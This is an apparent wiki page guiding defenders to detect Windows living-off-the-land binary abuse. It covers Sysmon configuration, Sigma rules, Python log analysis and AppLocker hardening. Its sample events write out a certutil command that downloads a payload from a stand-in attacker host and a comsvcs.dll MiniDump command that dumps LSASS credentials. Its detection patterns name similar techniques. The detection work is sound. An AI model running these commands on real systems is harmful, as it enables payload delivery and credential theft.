@@ -1,0 +1,510 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Detecting Living Off the Land Attacks | risks.dev</title>
+<meta name="description" content="Detect abuse of legitimate Windows binaries (LOLBins) used for living off the land attacks. Monitors process creation, command-line arguments, and...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/detecting-living-off-the-land-attacks">
+<meta property="og:title" content="Detecting Living Off the Land Attacks | risks.dev">
+<meta property="og:description" content="Detect abuse of legitimate Windows binaries (LOLBins) used for living off the land attacks. Monitors process creation, command-line arguments, and...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/detecting-living-off-the-land-attacks">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/threat-detection">Threat detection</a></nav>
+<h1>Detecting Living Off the Land Attacks</h1>
+<p class="lead">Detect abuse of legitimate Windows binaries (LOLBins) used for living off the land attacks. Monitors process creation, command-line arguments, and parent-child relationships to identify suspicious LOLBin execution patterns.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-verification">Verification</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 20, 2026: replaced an AppLocker option that doesn&#39;t exist.</p>
+</blockquote>
+<p>Monitor for suspicious use of legitimate Windows binaries (LOLBins)
+including certutil, mshta, rundll32, regsvr32, and others used in
+fileless and living-off-the-land attack techniques.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Building detection rules for SIEM or EDR platforms to catch LOLBin abuse in real time</li>
+<li>Investigating alerts where legitimate system binaries appear in unexpected execution contexts</li>
+<li>Threat hunting across endpoint telemetry for fileless attack indicators</li>
+<li>Hardening application whitelisting policies (AppLocker, WDAC) to restrict dangerous LOLBin usage</li>
+<li>Creating Sysmon configurations tuned to capture LOLBin-related process creation events</li>
+<li>Responding to incidents where adversaries bypassed AV by using only built-in OS tools</li>
+</ul>
+<p><strong>Do not use</strong> for blocking all LOLBin execution outright; these are legitimate system tools with valid administrative uses. Detection must focus on anomalous context (parent process, command-line arguments, network activity) rather than binary presence alone.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Sysmon v15+ installed on Windows endpoints with a tuned configuration (SwiftOnSecurity or Olaf Hartong baseline)</li>
+<li>SIEM platform ingesting Sysmon Event IDs 1 (Process Create), 3 (Network Connection), 7 (Image Loaded), 11 (File Create)</li>
+<li>Windows Event Log forwarding for Security Event IDs 4688 (Process Creation with command-line logging enabled)</li>
+<li>LOLBAS project reference: <a href="https://lolbas-project.github.io/" rel="nofollow noopener">https://lolbas-project.github.io/</a></li>
+<li>Python 3.8+ with <code>evtx</code>, <code>pandas</code> for offline log analysis</li>
+<li>Sigma rule repository for cross-platform detection rule authoring</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-deploy-a-lolbin-focused-sysmon-configuration">Step 1: Deploy a LOLBin-Focused Sysmon Configuration</h3>
+<p>Create a Sysmon config that captures the process creation and network events needed for LOLBin detection:</p>
+<pre tabindex="0"><code>&lt;!-- File: sysmon-lolbin-detection.xml --&gt;
+&lt;Sysmon schemaversion=&quot;4.90&quot;&gt;
+  &lt;EventFiltering&gt;
+    &lt;!-- Process Creation: capture all LOLBin executions with full command lines --&gt;
+    &lt;RuleGroup name=&quot;LOLBin Process Creation&quot; groupRelation=&quot;or&quot;&gt;
+      &lt;ProcessCreate onmatch=&quot;include&quot;&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;certutil.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;mshta.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;rundll32.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;regsvr32.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;msbuild.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;installutil.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;cmstp.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;wmic.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;bitsadmin.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;certreq.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;esentutl.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;expand.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;extrac32.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;findstr.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;hh.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;ie4uinit.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;mavinject.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;msiexec.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;odbcconf.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;pcalua.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;presentationhost.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;replace.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;xwizard.exe&lt;/Image&gt;
+        &lt;!-- PowerShell variants --&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;powershell.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;pwsh.exe&lt;/Image&gt;
+        &lt;!-- Script hosts --&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;cscript.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;wscript.exe&lt;/Image&gt;
+      &lt;/ProcessCreate&gt;
+    &lt;/RuleGroup&gt;
+
+    &lt;!-- Network connections from LOLBins (highly suspicious) --&gt;
+    &lt;RuleGroup name=&quot;LOLBin Network&quot; groupRelation=&quot;or&quot;&gt;
+      &lt;NetworkConnect onmatch=&quot;include&quot;&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;certutil.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;mshta.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;rundll32.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;regsvr32.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;msbuild.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;bitsadmin.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;expand.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;esentutl.exe&lt;/Image&gt;
+        &lt;Image condition=&quot;end with&quot;&gt;replace.exe&lt;/Image&gt;
+      &lt;/NetworkConnect&gt;
+    &lt;/RuleGroup&gt;
+  &lt;/EventFiltering&gt;
+&lt;/Sysmon&gt;</code></pre>
+<pre tabindex="0"><code># Install or update Sysmon with the LOLBin config
+sysmon64.exe -accepteula -i sysmon-lolbin-detection.xml
+
+# Update existing Sysmon installation
+sysmon64.exe -c sysmon-lolbin-detection.xml</code></pre>
+<h3 id="s-step-2-build-sigma-detection-rules-for-key-lolbins">Step 2: Build Sigma Detection Rules for Key LOLBins</h3>
+<p>Write Sigma rules that detect specific abuse patterns, translatable to any SIEM:</p>
+<pre tabindex="0"><code># File: sigma/certutil_download.yml
+title: Certutil Used to Download File
+id: a1b2c3d4-5678-9abc-def0-123456789abc
+status: stable
+description: &gt;
+  Detects certutil.exe being used to download files from remote URLs,
+  a common LOLBin technique for payload delivery (LOLBAS T1105).
+references:
+  - https://lolbas-project.github.io/lolbas/Binaries/Certutil/
+  - https://attack.mitre.org/techniques/T1105/
+author: Threat Detection Team
+date: 2026/01/20
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  selection:
+    Image|endswith: '\certutil.exe'
+    CommandLine|contains|all:
+      - 'urlcache'
+      - '-f'
+      - 'http'
+  condition: selection
+falsepositives:
+  - Legitimate certificate enrollment using certutil with URL parameters
+level: high
+tags:
+  - attack.defense_evasion
+  - attack.t1218
+  - attack.command_and_control
+  - attack.t1105</code></pre>
+<pre tabindex="0"><code># File: sigma/mshta_execution.yml
+title: MSHTA Executing Remote or Inline Script
+id: b2c3d4e5-6789-abcd-ef01-234567890bcd
+status: stable
+description: &gt;
+  Detects mshta.exe executing scripts from URLs or inline VBScript/JavaScript,
+  commonly used for application whitelisting bypass and initial access.
+references:
+  - https://lolbas-project.github.io/lolbas/Binaries/Mshta/
+  - https://attack.mitre.org/techniques/T1218/005/
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  selection_remote:
+    Image|endswith: '\mshta.exe'
+    CommandLine|contains: 'http'
+  selection_inline:
+    Image|endswith: '\mshta.exe'
+    CommandLine|contains:
+      - 'vbscript:'
+      - 'javascript:'
+  selection_parent_anomaly:
+    Image|endswith: '\mshta.exe'
+    ParentImage|endswith:
+      - '\winword.exe'
+      - '\excel.exe'
+      - '\outlook.exe'
+      - '\powerpnt.exe'
+  condition: selection_remote or selection_inline or selection_parent_anomaly
+falsepositives:
+  - Legacy HTA-based internal applications
+level: high</code></pre>
+<pre tabindex="0"><code># File: sigma/regsvr32_scrobj.yml
+title: Regsvr32 Squiblydoo Scriptlet Execution
+id: c3d4e5f6-7890-bcde-f012-345678901cde
+status: stable
+description: &gt;
+  Detects regsvr32.exe loading scrobj.dll with a remote scriptlet URL,
+  known as the Squiblydoo technique for AppLocker bypass.
+references:
+  - https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/
+  - https://attack.mitre.org/techniques/T1218/010/
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  selection:
+    Image|endswith: '\regsvr32.exe'
+    CommandLine|contains|all:
+      - 'scrobj.dll'
+      - '/i:'
+  condition: selection
+falsepositives:
+  - Legitimate COM scriptlet registration (rare in modern environments)
+level: critical</code></pre>
+<h3 id="s-step-3-analyze-sysmon-logs-for-lolbin-abuse-patterns">Step 3: Analyze Sysmon Logs for LOLBin Abuse Patterns</h3>
+<p>Parse and correlate Sysmon events to identify suspicious LOLBin execution:</p>
+<pre tabindex="0"><code>import json
+import re
+from datetime import datetime, timedelta
+from collections import defaultdict
+from pathlib import Path
+
+# Known LOLBins and their suspicious command-line indicators
+LOLBIN_SIGNATURES = {
+    &quot;certutil.exe&quot;: {
+        &quot;suspicious_args&quot;: [
+            r&quot;-urlcache\s+-f\s+http&quot;,
+            r&quot;-decode\s+&quot;,
+            r&quot;-encode\s+&quot;,
+            r&quot;-verifyctl\s+.*http&quot;,
+        ],
+        &quot;mitre&quot;: &quot;T1218, T1105&quot;,
+        &quot;severity&quot;: &quot;high&quot;
+    },
+    &quot;mshta.exe&quot;: {
+        &quot;suspicious_args&quot;: [
+            r&quot;https?://&quot;,
+            r&quot;vbscript:&quot;,
+            r&quot;javascript:&quot;,
+            r&quot;about:&quot;,
+        ],
+        &quot;mitre&quot;: &quot;T1218.005&quot;,
+        &quot;severity&quot;: &quot;high&quot;
+    },
+    &quot;rundll32.exe&quot;: {
+        &quot;suspicious_args&quot;: [
+            r&quot;javascript:&quot;,
+            r&quot;shell32\.dll.*ShellExec_RunDLL&quot;,
+            r&quot;\\\\.*\\.*\.dll&quot;,  # UNC path DLL loading
+            r&quot;comsvcs\.dll.*MiniDump&quot;,  # LSASS dump via comsvcs
+        ],
+        &quot;mitre&quot;: &quot;T1218.011&quot;,
+        &quot;severity&quot;: &quot;critical&quot;
+    },
+    &quot;regsvr32.exe&quot;: {
+        &quot;suspicious_args&quot;: [
+            r&quot;/s\s+/n\s+/u\s+/i:&quot;,
+            r&quot;scrobj\.dll&quot;,
+            r&quot;https?://&quot;,
+        ],
+        &quot;mitre&quot;: &quot;T1218.010&quot;,
+        &quot;severity&quot;: &quot;critical&quot;
+    },
+    &quot;bitsadmin.exe&quot;: {
+        &quot;suspicious_args&quot;: [
+            r&quot;/transfer\s+.*https?://&quot;,
+            r&quot;/create\s+.*\/addfile\s+.*https?://&quot;,
+            r&quot;/SetNotifyCmdLine&quot;,
+        ],
+        &quot;mitre&quot;: &quot;T1197&quot;,
+        &quot;severity&quot;: &quot;high&quot;
+    },
+    &quot;wmic.exe&quot;: {
+        &quot;suspicious_args&quot;: [
+            r&quot;process\s+call\s+create&quot;,
+            r&quot;/node:&quot;,
+            r&quot;os\s+get\s+/format:.*https?://&quot;,
+            r&quot;xsl.*https?://&quot;,
+        ],
+        &quot;mitre&quot;: &quot;T1047&quot;,
+        &quot;severity&quot;: &quot;high&quot;
+    },
+    &quot;msbuild.exe&quot;: {
+        &quot;suspicious_args&quot;: [
+            r&quot;\.xml\b&quot;,
+            r&quot;\.csproj\b&quot;,
+            r&quot;\\temp\\&quot;,
+            r&quot;\\appdata\\&quot;,
+        ],
+        &quot;mitre&quot;: &quot;T1127.001&quot;,
+        &quot;severity&quot;: &quot;high&quot;
+    },
+    &quot;mavinject.exe&quot;: {
+        &quot;suspicious_args&quot;: [
+            r&quot;/INJECTRUNNING\s+\d+&quot;,
+        ],
+        &quot;mitre&quot;: &quot;T1218.013&quot;,
+        &quot;severity&quot;: &quot;critical&quot;
+    },
+}
+
+def analyze_sysmon_events(events):
+    &quot;&quot;&quot;Analyze Sysmon process creation events for LOLBin abuse.&quot;&quot;&quot;
+    alerts = []
+
+    for event in events:
+        image = event.get(&quot;Image&quot;, &quot;&quot;).lower()
+        cmdline = event.get(&quot;CommandLine&quot;, &quot;&quot;)
+        parent = event.get(&quot;ParentImage&quot;, &quot;&quot;)
+
+        # Check if the process is a known LOLBin
+        for lolbin, config in LOLBIN_SIGNATURES.items():
+            if image.endswith(lolbin.lower()):
+                for pattern in config[&quot;suspicious_args&quot;]:
+                    if re.search(pattern, cmdline, re.IGNORECASE):
+                        alert = {
+                            &quot;timestamp&quot;: event.get(&quot;UtcTime&quot;, &quot;&quot;),
+                            &quot;hostname&quot;: event.get(&quot;Computer&quot;, &quot;&quot;),
+                            &quot;lolbin&quot;: lolbin,
+                            &quot;command_line&quot;: cmdline,
+                            &quot;parent_process&quot;: parent,
+                            &quot;user&quot;: event.get(&quot;User&quot;, &quot;&quot;),
+                            &quot;process_id&quot;: event.get(&quot;ProcessId&quot;, &quot;&quot;),
+                            &quot;parent_pid&quot;: event.get(&quot;ParentProcessId&quot;, &quot;&quot;),
+                            &quot;mitre_technique&quot;: config[&quot;mitre&quot;],
+                            &quot;severity&quot;: config[&quot;severity&quot;],
+                            &quot;matched_pattern&quot;: pattern,
+                        }
+                        alerts.append(alert)
+                        break
+    return alerts
+
+# Example usage with parsed Sysmon events
+sample_events = [
+    {
+        &quot;UtcTime&quot;: &quot;2026-01-20 14:32:15.000&quot;,
+        &quot;Computer&quot;: &quot;WORKSTATION-01&quot;,
+        &quot;Image&quot;: &quot;C:\\Windows\\System32\\certutil.exe&quot;,
+        &quot;CommandLine&quot;: &quot;certutil.exe -urlcache -f http://evil.example.com/payload.exe C:\\temp\\update.exe&quot;,
+        &quot;ParentImage&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;,
+        &quot;User&quot;: &quot;CORP\\jsmith&quot;,
+        &quot;ProcessId&quot;: &quot;4532&quot;,
+        &quot;ParentProcessId&quot;: &quot;2108&quot;,
+    },
+    {
+        &quot;UtcTime&quot;: &quot;2026-01-20 14:33:01.000&quot;,
+        &quot;Computer&quot;: &quot;WORKSTATION-01&quot;,
+        &quot;Image&quot;: &quot;C:\\Windows\\System32\\rundll32.exe&quot;,
+        &quot;CommandLine&quot;: &quot;rundll32.exe comsvcs.dll, MiniDump 624 C:\\temp\\dump.bin full&quot;,
+        &quot;ParentImage&quot;: &quot;C:\\Windows\\System32\\cmd.exe&quot;,
+        &quot;User&quot;: &quot;CORP\\jsmith&quot;,
+        &quot;ProcessId&quot;: &quot;5128&quot;,
+        &quot;ParentProcessId&quot;: &quot;2108&quot;,
+    },
+]
+
+alerts = analyze_sysmon_events(sample_events)
+for alert in alerts:
+    print(f&quot;[{alert['severity'].upper()}] {alert['lolbin']} on {alert['hostname']}&quot;)
+    print(f&quot;  MITRE: {alert['mitre_technique']}&quot;)
+    print(f&quot;  Command: {alert['command_line'][:120]}&quot;)
+    print(f&quot;  Parent: {alert['parent_process']}&quot;)
+    print(f&quot;  User: {alert['user']}&quot;)
+    print()</code></pre>
+<h3 id="s-step-4-detect-lolbin-network-connections">Step 4: Detect LOLBin Network Connections</h3>
+<p>LOLBins making outbound network connections is a strong indicator of malicious use:</p>
+<pre tabindex="0"><code>def detect_lolbin_network_activity(network_events, process_events):
+    &quot;&quot;&quot;Correlate Sysmon network events (ID 3) with process creation (ID 1)
+    to find LOLBins making outbound connections.&quot;&quot;&quot;
+
+    # LOLBins that should rarely make outbound connections
+    NETWORK_SUSPICIOUS = {
+        &quot;certutil.exe&quot;, &quot;mshta.exe&quot;, &quot;rundll32.exe&quot;, &quot;regsvr32.exe&quot;,
+        &quot;msbuild.exe&quot;, &quot;installutil.exe&quot;, &quot;bitsadmin.exe&quot;, &quot;esentutl.exe&quot;,
+        &quot;expand.exe&quot;, &quot;replace.exe&quot;, &quot;cmstp.exe&quot;, &quot;presentationhost.exe&quot;,
+    }
+
+    alerts = []
+    for event in network_events:
+        image = event.get(&quot;Image&quot;, &quot;&quot;).lower()
+        binary_name = image.split(&quot;\\&quot;)[-1] if &quot;\\&quot; in image else image
+
+        if binary_name in NETWORK_SUSPICIOUS:
+            dest_ip = event.get(&quot;DestinationIp&quot;, &quot;&quot;)
+            dest_port = event.get(&quot;DestinationPort&quot;, &quot;&quot;)
+
+            # Skip localhost and internal DNS
+            if dest_ip.startswith(&quot;127.&quot;) or dest_ip == &quot;::1&quot;:
+                continue
+
+            alert = {
+                &quot;type&quot;: &quot;lolbin_network_connection&quot;,
+                &quot;binary&quot;: binary_name,
+                &quot;destination_ip&quot;: dest_ip,
+                &quot;destination_port&quot;: dest_port,
+                &quot;destination_hostname&quot;: event.get(&quot;DestinationHostname&quot;, &quot;&quot;),
+                &quot;source_ip&quot;: event.get(&quot;SourceIp&quot;, &quot;&quot;),
+                &quot;user&quot;: event.get(&quot;User&quot;, &quot;&quot;),
+                &quot;timestamp&quot;: event.get(&quot;UtcTime&quot;, &quot;&quot;),
+                &quot;severity&quot;: &quot;critical&quot;,
+            }
+            alerts.append(alert)
+            print(f&quot;[CRITICAL] {binary_name} connected to &quot;
+                  f&quot;{dest_ip}:{dest_port} ({event.get('DestinationHostname', 'N/A')})&quot;)
+
+    return alerts</code></pre>
+<h3 id="s-step-5-monitor-anomalous-parent-child-process-relationships">Step 5: Monitor Anomalous Parent-Child Process Relationships</h3>
+<pre tabindex="0"><code># Suspicious parent-child relationships indicating LOLBin abuse
+SUSPICIOUS_PARENT_CHILD = [
+    # Office apps spawning LOLBins (macro execution)
+    {&quot;parent&quot;: [&quot;winword.exe&quot;, &quot;excel.exe&quot;, &quot;powerpnt.exe&quot;, &quot;outlook.exe&quot;],
+     &quot;child&quot;: [&quot;cmd.exe&quot;, &quot;powershell.exe&quot;, &quot;pwsh.exe&quot;, &quot;mshta.exe&quot;,
+               &quot;wscript.exe&quot;, &quot;cscript.exe&quot;, &quot;certutil.exe&quot;],
+     &quot;severity&quot;: &quot;critical&quot;, &quot;mitre&quot;: &quot;T1204.002&quot;},
+
+    # Explorer spawning script interpreters directly
+    {&quot;parent&quot;: [&quot;explorer.exe&quot;],
+     &quot;child&quot;: [&quot;mshta.exe&quot;, &quot;regsvr32.exe&quot;, &quot;msbuild.exe&quot;],
+     &quot;severity&quot;: &quot;high&quot;, &quot;mitre&quot;: &quot;T1218&quot;},
+
+    # WMI provider spawning processes (lateral movement)
+    {&quot;parent&quot;: [&quot;wmiprvse.exe&quot;],
+     &quot;child&quot;: [&quot;cmd.exe&quot;, &quot;powershell.exe&quot;, &quot;mshta.exe&quot;],
+     &quot;severity&quot;: &quot;critical&quot;, &quot;mitre&quot;: &quot;T1047&quot;},
+
+    # Services spawning unusual children
+    {&quot;parent&quot;: [&quot;services.exe&quot;],
+     &quot;child&quot;: [&quot;cmd.exe&quot;, &quot;powershell.exe&quot;, &quot;mshta.exe&quot;, &quot;rundll32.exe&quot;],
+     &quot;severity&quot;: &quot;high&quot;, &quot;mitre&quot;: &quot;T1543.003&quot;},
+]
+
+def check_parent_child_anomaly(event):
+    &quot;&quot;&quot;Check if a process creation event has a suspicious parent-child pair.&quot;&quot;&quot;
+    parent = event.get(&quot;ParentImage&quot;, &quot;&quot;).split(&quot;\\&quot;)[-1].lower()
+    child = event.get(&quot;Image&quot;, &quot;&quot;).split(&quot;\\&quot;)[-1].lower()
+
+    for rule in SUSPICIOUS_PARENT_CHILD:
+        if parent in rule[&quot;parent&quot;] and child in rule[&quot;child&quot;]:
+            return {
+                &quot;alert_type&quot;: &quot;suspicious_parent_child&quot;,
+                &quot;parent&quot;: parent,
+                &quot;child&quot;: child,
+                &quot;command_line&quot;: event.get(&quot;CommandLine&quot;, &quot;&quot;),
+                &quot;mitre&quot;: rule[&quot;mitre&quot;],
+                &quot;severity&quot;: rule[&quot;severity&quot;],
+                &quot;hostname&quot;: event.get(&quot;Computer&quot;, &quot;&quot;),
+                &quot;user&quot;: event.get(&quot;User&quot;, &quot;&quot;),
+                &quot;timestamp&quot;: event.get(&quot;UtcTime&quot;, &quot;&quot;),
+            }
+    return None</code></pre>
+<h3 id="s-step-6-implement-applocker-or-wdac-hardening">Step 6: Implement AppLocker or WDAC Hardening</h3>
+<p>Restrict unnecessary LOLBin execution with application control policies:</p>
+<pre tabindex="0"><code># Query current AppLocker policy
+Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections
+
+# Create a rule that blocks certutil for everyone, administrators included.
+# New-AppLockerPolicy only makes Allow rules, so change the action in the XML.
+# Keep AppLocker's default Allow rules, or everything else is blocked too.
+Get-AppLockerFileInformation -Path &quot;C:\Windows\System32\certutil.exe&quot; |
+    New-AppLockerPolicy -RuleType Publisher -RuleNamePrefix &quot;Block&quot; -User &quot;S-1-1-0&quot; -Xml |
+    ForEach-Object { $_ -replace 'Action=&quot;Allow&quot;', 'Action=&quot;Deny&quot;' } |
+    Out-File AppLocker_Block_Certutil.xml
+# Review the file, test it in audit mode, then run:
+#   Set-AppLockerPolicy -XmlPolicy AppLocker_Block_Certutil.xml -Merge
+
+# Export current policy for backup before applying changes
+Get-AppLockerPolicy -Effective -Xml &gt; AppLocker_Backup.xml
+
+# Block specific LOLBins for standard users via GPO script
+$lolbins_to_restrict = @(
+    &quot;mshta.exe&quot;, &quot;cmstp.exe&quot;, &quot;msbuild.exe&quot;, &quot;installutil.exe&quot;,
+    &quot;regsvr32.exe&quot;, &quot;presentationhost.exe&quot;, &quot;ie4uinit.exe&quot;,
+    &quot;mavinject.exe&quot;, &quot;xwizard.exe&quot;
+)
+
+foreach ($binary in $lolbins_to_restrict) {
+    $path = &quot;C:\Windows\System32\$binary&quot;
+    if (Test-Path $path) {
+        Write-Output &quot;Restricting: $path&quot;
+        # Apply WDAC deny rule via PowerShell
+        # In production, use Group Policy or Intune WDAC policies
+    }
+}</code></pre>
+<h2 id="s-verification">Verification</h2>
+<ul>
+<li>Confirm Sysmon is logging Event ID 1 (Process Creation) with full command-line arguments for all listed LOLBins</li>
+<li>Validate Sigma rules convert correctly to your SIEM query language using <code>sigmac</code> or <code>sigma-cli</code></li>
+<li>Test detection by executing benign LOLBin commands in a lab environment and confirming alerts fire</li>
+<li>Verify parent-child anomaly detection catches Office-to-LOLBin chains (e.g., <code>winword.exe</code> spawning <code>certutil.exe</code>)</li>
+<li>Confirm LOLBin network connection detection triggers when <code>certutil.exe</code> or <code>mshta.exe</code> reach out to external IPs</li>
+<li>Check that AppLocker or WDAC policies do not break legitimate administrative workflows before deploying to production</li>
+<li>Validate false positive rates by running detection rules against 7 days of baseline telemetry from a clean environment</li>
+<li>Cross-reference detections against the LOLBAS project database at <a href="https://lolbas-project.github.io/" rel="nofollow noopener">https://lolbas-project.github.io/</a> for completeness</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/threat-detection">Threat detection</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>detecting-living-off-the-land-attacks</code></li>
+<li>MITRE ATT&amp;CK: T1078, T1190, T1059</li>
+<li>NIST CSF: DE.CM-01, DE.AE-02, DE.AE-06, ID.RA-05</li>
+<li><a href="/skills/detecting-living-off-the-land-attacks/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-living-off-the-land-with-lolbas">Detecting Living Off the Land with LOLBAS</a></li><li><a href="/wiki/guides/hunting-for-lolbins-execution-in-endpoint-logs">Hunting for LOLBins Execution in Endpoint Logs</a></li><li><a href="/wiki/guides/detecting-fileless-malware-techniques">Detecting Fileless Malware Techniques</a></li><li><a href="/wiki/guides/hunting-for-living-off-the-land-binaries">Hunting for Living-off-the-Land Binaries (LOLBins)</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
